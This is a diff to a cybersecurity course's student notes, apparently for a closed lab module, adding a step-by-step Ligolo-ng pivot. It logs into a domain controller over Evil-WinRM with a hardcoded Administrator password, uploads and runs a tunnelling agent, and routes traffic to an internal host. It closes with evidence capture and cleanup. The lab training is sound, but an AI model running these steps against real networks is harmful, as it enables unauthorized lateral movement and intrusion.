@@ -2,14 +2,19 @@
 id: M11-STUDENT
 title: M11 Student Notes
 type: student-notes
-status: in-review
-version: "0.9.0"
+status: validated
+version: "1.0.0"
 owner: TCOD
 audience: [cadre, student]
 export: include
-last_reviewed: 2026-08-07
+last_reviewed: 2026-09-22
 tags: [student-notes, pivoting, proxychains, ligolo-ng, port-forwarding, persistence-awareness, lab-03]
 module: M11
+reviewers:
+  - technical-reviewer
+  - instructional-reviewer
+approved_by: TCOD
+release_date: 2026-09-22
 ---
 
 # M11 Student Notes
@@ -278,6 +283,334 @@ Approved endpoint:
 
 ```text
 Single-hop pivoted access to the approved internal target was demonstrated, evidenced, and stopped.
+```
+
+## Ligolo-ng execution flow:
+
+### I. Set variables on Kali
+
+Run on Kali:
+
+```bash
+export KALI_LAB_IP="10.10.10.1"
+export DC_IP="10.10.10.10"
+export M11_TARGET="172.16.0.1"
+```
+
+Validate Kali interface state:
+
+```bash
+ip -br -4 addr
+```
+
+Expected relevant interfaces:
+
+```text
+ethX    10.10.10.1/24
+```
+
+The `10.10.10.1/24` address needs to be set on relevant interface connected to LAB 3. The final route validation only needs to show `dev ligolo`.
+
+### II. Confirm pre-pivot state from Kali
+
+Run on Kali:
+
+```bash
+ping -c 2 "$DC_IP"
+curl -m 5 -v "http://$M11_TARGET/health.txt"
+```
+
+Expected result:
+
+```text
+10.10.10.10 responds.
+172.16.0.1 does not return the health page before the pivot.
+```
+
+Do not continue if Kali can already reach `172.16.0.1` directly. That means the topology is wrong for the pivot exercise.
+
+### III. Prepare the Kali working directory
+
+Run on Kali:
+
+```bash
+mkdir -p ~/codec-m11-ligolo
+cd ~/codec-m11-ligolo
+```
+
+Locate the Ligolo proxy and Windows agent binary:
+
+```bash
+command -v ligolo-proxy
+find /usr -iname '*ligolo*agent*windows*amd64*.exe' 2>/dev/null
+```
+
+Expected locations:
+```
+/usr/bin/ligolo-proxy
+/usr/share/ligolo-ng-common-binaries/ligolo-ng_agent_0.9.1_windows_amd64.exe
+```
+
+Copy the Windows agent into the working directory. Adjust the source path if your `find` output is different:
+
+```bash
+AGENT_SRC=$(find /usr -iname '*ligolo*agent*windows*amd64*.exe' 2>/dev/null | head -n 1)
+cp "$AGENT_SRC" ./ligolo-agent.exe
+ls -lh ./ligolo-agent.exe
+```
+
+### IV. Start Ligolo proxy on Kali
+
+Run on Kali in Terminal 1:
+
+```bash
+cd ~/codec-m11-ligolo
+sudo ligolo-proxy -selfcert -laddr 0.0.0.0:11601
+```
+
+Inside the Ligolo console, get the current certificate fingerprint:
+
+```text
+certificate_fingerprint
+```
+
+Copy the fingerprint. Use the fingerprint from the current proxy run only.
+
+> [!warning]
+> If the Ligolo proxy is restarted, get a new certificate fingerprint and use that new value when starting the agent.
+
+### V. Connect to `hermanos-dc` from Kali
+
+Open Kali Terminal 2:
+
+```bash
+export KALI_LAB_IP="10.10.10.1"
+export DC_IP="10.10.10.10"
+export M11_TARGET="172.16.0.1"
+
+cd ~/codec-m11-ligolo
+evil-winrm -i "$DC_IP" -u Administrator -p 'P@$$w0rd!'
+```
+
+Inside Evil-WinRM on `hermanos-dc`, create a staging directory:
+
+```powershell
+New-Item -ItemType Directory -Force -Path C:\ProgramData\CODEC-M11
+Set-Location C:\ProgramData\CODEC-M11
+```
+
+Upload the Ligolo agent:
+
+```powershell
+upload ligolo-agent.exe C:\ProgramData\CODEC-M11\ligolo-agent.exe
+```
+
+Confirm the file exists:
+
+```powershell
+Get-ChildItem C:\ProgramData\CODEC-M11
+```
+
+Validate that `hermanos-dc` can reach the Ligolo proxy listener on Kali:
+
+```powershell
+Test-NetConnection 10.10.10.1 -Port 11601
+```
+
+Expected result:
+
+```text
+TcpTestSucceeded : True
+```
+
+### VI. Start the Ligolo agent on `hermanos-dc`
+
+In the same Evil-WinRM session, set the Kali IP and the current fingerprint:
+
+```powershell
+$Kali = "10.10.10.1"
+$Fingerprint = "<CURRENT_LIGOLO_CERTIFICATE_FINGERPRINT>"
+```
+
+Start the agent:
+
+```powershell
+C:\ProgramData\CODEC-M11\ligolo-agent.exe -connect "${Kali}:11601" -accept-fingerprint $Fingerprint
+```
+
+Expected agent-side output:
+
+```text
+Connection established
+```
+
+Leave this Evil-WinRM session open while the agent is running.
+
+### VII. Select the session and verify agent interfaces
+
+Return to the Ligolo console on Kali Terminal 1.
+
+Select the agent session:
+
+```text
+session
+```
+
+Select the `LOSPOLLOS\Administrator@hermanos-dc` session.
+
+Display the agent-side interfaces:
+
+```text
+ifconfig
+```
+
+Expected relevant interfaces:
+
+```text
+10.10.10.10/24
+172.16.0.13/24
+```
+
+Do not continue unless the agent sees `172.16.0.13/24`.
+
+### VIII. Create the Ligolo interface and add only the approved target route
+
+In the Ligolo console:
+
+```text
+ifcreate --name ligolo
+add_route --name ligolo --route 172.16.0.1/32
+iflist
+tunnel_start --tun ligolo
+```
+
+Expected `iflist` route state before or after tunnel start:
+
+```text
+ligolo    172.16.0.1/32
+```
+
+Do not add either of these routes:
+
+```text
+10.10.10.0/24
+10.10.10.10/24
+```
+
+Those routes break the control path between Kali and the agent.
+
+Validate tunnel binding:
+
+```text
+tunnel_list
+```
+
+Expected tunnel condition:
+
+```text
+INTERFACE = ligolo
+STATUS    = Online
+```
+
+Do not continue until `tunnel_list` shows the agent bound to the `ligolo` interface.
+
+### IX. Add the Kali host route through Ligolo
+
+Open Kali Terminal 3:
+
+```bash
+sudo ip route replace 172.16.0.1/32 dev ligolo
+ip route get 172.16.0.1
+```
+
+Expected condition:
+
+```text
+172.16.0.1 dev ligolo ...
+```
+
+The displayed `src` value does not need to be forced. In the tested lab, the working path may display a NAT-side source such as `10.0.2.15`. That is acceptable as long as the route uses `dev ligolo` and the health page returns successfully.
+
+### X. Validate the pivoted web page
+
+Run on Kali Terminal 3:
+
+```bash
+curl -4 --http1.1 --no-keepalive -m 10 -v http://172.16.0.1/health.txt
+```
+
+Expected successful result:
+
+```text
+HTTP/1.0 200 OK
+Server: CODEC-M11-PivotTarget/1.1 Python/3.11.2
+CODEC-M11-PIVOT-TARGET:OK
+Target: 172.16.0.1/24
+Purpose: controlled pivoted-reachability validation only
+```
+
+Optional browser check:
+
+```bash
+firefox http://172.16.0.1/
+```
+
+The approved M11 endpoint is reached when Kali can view the M11 Debian page through the Ligolo-ng pivot via `hermanos-dc`.
+
+### XI. Evidence capture
+
+Run on Kali:
+
+```bash
+mkdir -p ~/codec-m11-ligolo/evidence
+{
+  echo "=== Date ==="
+  date
+  echo
+  echo "=== Route to M11 target ==="
+  ip route get 172.16.0.1
+  echo
+  echo "=== Ligolo validation ==="
+  curl -4 --http1.1 --no-keepalive -m 10 -s http://172.16.0.1/health.txt
+} | tee ~/codec-m11-ligolo/evidence/m11-ligolo-pivot-evidence.txt
+```
+
+Review the evidence:
+
+```bash
+cat ~/codec-m11-ligolo/evidence/m11-ligolo-pivot-evidence.txt
+```
+
+The evidence should show:
+
+```text
+Route to 172.16.0.1 uses dev ligolo.
+The health endpoint returns CODEC-M11-PIVOT-TARGET:OK.
+```
+
+### XII. Stop and clean up
+
+In the Ligolo console:
+
+```text
+tunnel_stop
+```
+
+If `tunnel_stop` is not available or the console is unresponsive, stop the proxy with `Ctrl+C`.
+
+On Kali:
+
+```bash
+sudo ip route del 172.16.0.1/32 dev ligolo 2>/dev/null || true
+sudo ip link delete ligolo 2>/dev/null || true
+```
+
+On `hermanos-dc`, stop the agent with `Ctrl+C` in the Evil-WinRM session that is running it.
+
+Optional artifact cleanup on `hermanos-dc`:
+
+```powershell
+Remove-Item -Force C:\ProgramData\CODEC-M11\ligolo-agent.exe
 ```
 
 ---
